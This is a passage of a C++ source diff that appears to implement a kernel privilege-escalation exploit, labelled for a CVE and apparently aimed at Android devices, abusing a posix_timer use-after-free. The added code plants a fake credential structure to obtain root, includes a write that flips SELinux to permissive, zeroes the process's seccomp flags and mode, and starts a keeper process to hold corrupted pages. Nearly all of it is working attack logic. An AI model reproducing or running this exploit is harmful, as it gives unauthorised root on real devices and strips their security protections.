+             * landed probe keys on uid change, not on uid == 0. */
+            if (!victim::capture_w2_baseline(&context)) {
+                pr_error("W2: baseline uid probe failed; child silent\n");
+                return StageResult::Failed;
+            }
+            const RetryPolicy policy{
+                .attempts = session.profile.w2_attempts(),
+                .settle_usec = session.profile.w2_settle_us(),
+                .write_backoff_usec = session.profile.w2_settle_us(),
+                .failure_reason = "write failed",
+            };
+            /* Upstream shape: one reclaim write per attempt — the fake cred
+             * IS the reclaimed node, and rb_erase sets task->cred to it. No
+             * kernel-side uid/euid repairs: those uids are pointer fragments
+             * by design; the worker normalizes them via setresuid(0,0,0)
+             * after fork. Every extra repair plant was an extra reclaim
+             * lottery that discarded an already-landed fake cred on miss. */
+            uint32_t control_fired = 0;
+            const bool rooted = retry_stage(
+                    policy, "W2: fake cred",
+                    [&](uint32_t attempt) {
+                        uintptr_t write_target = target;
+                        const char *what = "W2: fake cred";
+                        /* Diagnostic control: after two verified misses, aim
+                         * the identical mode-2 payload at the SELinux word.
+                         * pc = node address; its byte 7 is 0x00, so a landed
+                         * control flips enforcing to 0 (permissive). */
+                        if (attempt == 3) {
+                            const uint64_t enforcing_image = image_address(
+                                    session.profile.values()->offsets.selinux_enforcing);
+                            write_target = static_cast<uintptr_t>(
+                                    enforcing_image + ptimer_slide() - 7);
+                            what = "W2: control";
+                            control_fired = attempt;
+                            pr_warning("W2: control write at attempt %u\n", attempt);
+                        }
+                        return write_stage(session, write_target,
+                                           static_cast<int32_t>(
+                                                   memory::WriteMode::Credential),
+                                           what);
+                    },
+                    [&] { return victim::verify_w2_landed_stage(&context); });
+            if (!rooted && control_fired) {
+                if (attack::check_selinux_off())
+                    pr_error("W2 CONTROL: mode=2 write LANDED on a known target; "
+                             "leaked task pointer is the prime suspect\n");
+                else
+                    pr_error("W2 CONTROL: mode=2 write did not land even on a known "
+                             "target; mode-2 node shape/erase path suspect\n");
+            }
+            if (rooted) {
+                chain.ever_rooted = 1;
+                /* The reclaimed pages carry stale timerqueue nodes; a keeper
+                 * process must hold them after this process exits. */
+                if (ptimer_retain_pages() != 0) {
+                    pr_warning("W2: page keeper failed to start\n");
+                }
+                return StageResult::Continue;
+            }
+            /* A planted page cannot be reaped; leave the child parked and let
+             * the process end dirty. */
+            pr_warning("W2: fake cred write did not verify; child left parked\n");
+            return StageResult::Failed;
+        }
+
+        StageResult w3(ExploitSession &session, VictimChain &chain,
+                       const uint64_t task) {
+            if (!attack::process_has_seccomp()) {
+                pr_success("no seccomp filter; skipping W3\n");
+                chain.seccomp_ok = 1;
+                return StageResult::Continue;
+            }
+            victim::w2_stage_context context = {.pipes = session.victim};
+            const uintptr_t flags_target = static_cast<uintptr_t>(
+                    task + kernel::TASK_THREAD_INFO_FLAGS_OFF);
+            const uintptr_t mode_target = static_cast<uintptr_t>(
+                    task + profile::task_seccomp_off());
+            const RetryPolicy policy{
+                .attempts = session.profile.w3_attempts(),
+                .settle_usec = session.profile.w3_settle_us(),
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W3: TIF_SECCOMP",
+                        [&](uint32_t) {
+                            if (!write_stage(
+                                        session, flags_target,
+                                        static_cast<int32_t>(memory::WriteMode::Zero),
+                                        "W3: TIF_SECCOMP")) {
+                                return false;
+                            }
+                            usleep(session.profile.w3_settle_us());
+                            return write_stage(
+                                    session, mode_target,
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W3: seccomp mode");
+                        },
+                        [&] { return victim::verify_seccomp_probe_stage(&context); })) {
+                chain.seccomp_ok = 1;
+                return StageResult::Continue;
+            }
+            pr_warning("W3: seccomp clear failed; late-load may stay blocked\n");
+            return StageResult::Continue;
+        }
+    } // namespace
+
+    StageResult Cve2026_98260Policy::run_setup(ExploitSession &session,
+                                               const profile::kernel_offsets &decoded,
+                                               const char *debug_dir,
+                                               bool force_attack) {
+        support::disable_rseq_for_thread();
+        kernel::set_unbuffer();
+        signal(SIGPIPE, SIG_IGN);
+        kernel::set_limit();
+        route::reserve_standard_io();
+        if (config::runtime_config_snapshot().init() != 0) {
+            pr_error("runtime configuration failed errno=%d\n", errno);
+            throw FatalError{};
+        }
+        if (debug_dir && debug_dir[0])
+            config::runtime_config_snapshot().debug_dir = debug_dir;
+        if (!session.profile.loaded())
+            attack::install_profile(decoded);
+        if (!force_attack && ksu_root_owned()) {
+            pr_warning("%s already has root; skipping exploit\n",
+                       config::runtime_config_snapshot().is_apatch() ? "APatch" : "KernelSU");
+            return StageResult::Done;
+        }
+        attack::apply_iomem_cache();
+        support::log_startup_context();
+        support::init_p0_profile();
+        kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
+        pr_info("main thread running on cpu=%d\n", sched_getcpu());
+        attack::timer_reset();
+        attack::timer_mark("exploit start");
+        if (!route::posix_timer_geometry_valid(session.profile)) {
+            pr_error("posix_timer_uaf geometry is incomplete\n");
+            throw FatalError{};
+        }
+        struct ptimer_config config{};
+        if (!route::posix_timer_build_config(session.profile, session.addresses,
+                                             &config) ||
+            ptimer_setup(&config) != 0) {
+            pr_error("posix_timer setup failed\n");
+            return StageResult::Failed;
+        }
+        pr_info("ptimer cfg site=%#llx static=%#llx alloc=%u/%u/%u task=%u "
+                "root_user=%#llx user_ns=%#llx ucounts=%#llx groups=%#llx\n",
+                static_cast<unsigned long long>(config.timer_site_low21),
+                static_cast<unsigned long long>(config.timer_site_static),
+                config.timer_alloc_size, config.cred_req_size,
+                config.cred_alloc_size, config.task_alloc_size,
+                static_cast<unsigned long long>(config.root_user_off),
+                static_cast<unsigned long long>(config.init_user_ns_off),
+                static_cast<unsigned long long>(config.init_ucounts_off),
+                static_cast<unsigned long long>(config.init_groups_off));
+        return StageResult::Continue;
+    }
+
+    template <class Middleware>
+    Status Cve2026_98260Policy::attack_write(ExploitSession &session,
+                                             const memory::WriteRequest &request,
+                                             const char *desc) {
+        (void)session;
+        pr_info("=== %s === target=0x%016zx mode=%d\n", desc,
+                request.target, static_cast<int32_t>(request.mode));
+        /* The 98260 write lands through the timerqueue erase, so it accepts
+         * kernel image addresses (text/data mapping) as well as the direct
+         * map. Anything outside both windows is refused. */
+        bool allowed = attack::in_direct_map(request.target) != 0;
+        if (!allowed) {
+            const uint64_t image_base =
+                    static_cast<uint64_t>(kernel::KIMAGE_TEXT_BASE) + ptimer_slide();
+            const uint64_t target = static_cast<uint64_t>(request.target);
+            allowed = target >= image_base && target < image_base + 0x40000000ULL;
+        }
+        if (!allowed) {
+            pr_warning("  target is outside the kernel image and direct map, not writing\n");
+            return 0;
+        }
+        const route::RouteStatus status = Middleware::run(&request);
+        if (status.code != route::ROUTE_OK) {
+            pr_warning("  posix_timer route did not produce a write (code=%d)\n",
+                       static_cast<int32_t>(status.code));
+            return 0;
+        }
+        return 1;
+    }
+
+    template <class Middleware>
+    StageResult Cve2026_98260Policy::run(ExploitSession &session,
+                                         const profile::kernel_offsets &decoded,
+                                         const char *debug_dir, bool force_attack,
+                                         VictimChain &chain) {
+        switch (run_setup(session, decoded, debug_dir, force_attack)) {
+            case StageResult::Failed: return StageResult::Failed;
+            case StageResult::Done: return StageResult::Done;
+            case StageResult::Continue: break;
+        }
+        switch (w1_vr(session)) {
+            case StageResult::Failed: return StageResult::Failed;
+            case StageResult::Done: return StageResult::Done;
+            case StageResult::Continue: break;
+        }
+        switch (w1(session)) {
+            case StageResult::Failed: return StageResult::Failed;
+            case StageResult::Done: return StageResult::Done;
+            case StageResult::Continue: break;
+        }
+        switch (w1b(session)) {
+            case StageResult::Failed: return StageResult::Failed;
+            case StageResult::Done: return StageResult::Done;
+            case StageResult::Continue: break;
+        }
+        uint64_t task = 0;
+        switch (w2(session, chain, task)) {
+            case StageResult::Failed: return StageResult::Failed;
+            case StageResult::Done: return StageResult::Done;
+            case StageResult::Continue: break;
+        }
+        switch (w3(session, chain, task)) {
+            case StageResult::Failed: return StageResult::Failed;
+            case StageResult::Done: return StageResult::Done;
+            case StageResult::Continue: break;
+        }
+        return StageResult::Continue;
+    }
+
+    template Status Cve2026_98260Policy::attack_write<route::PosixTimerPolicy>(
+            ExploitSession &, const memory::WriteRequest &, const char *);
+    template StageResult Cve2026_98260Policy::run<route::PosixTimerPolicy>(
+            ExploitSession &, const profile::kernel_offsets &, const char *, bool, VictimChain &);
+} // namespace lsprivilege::session::backend
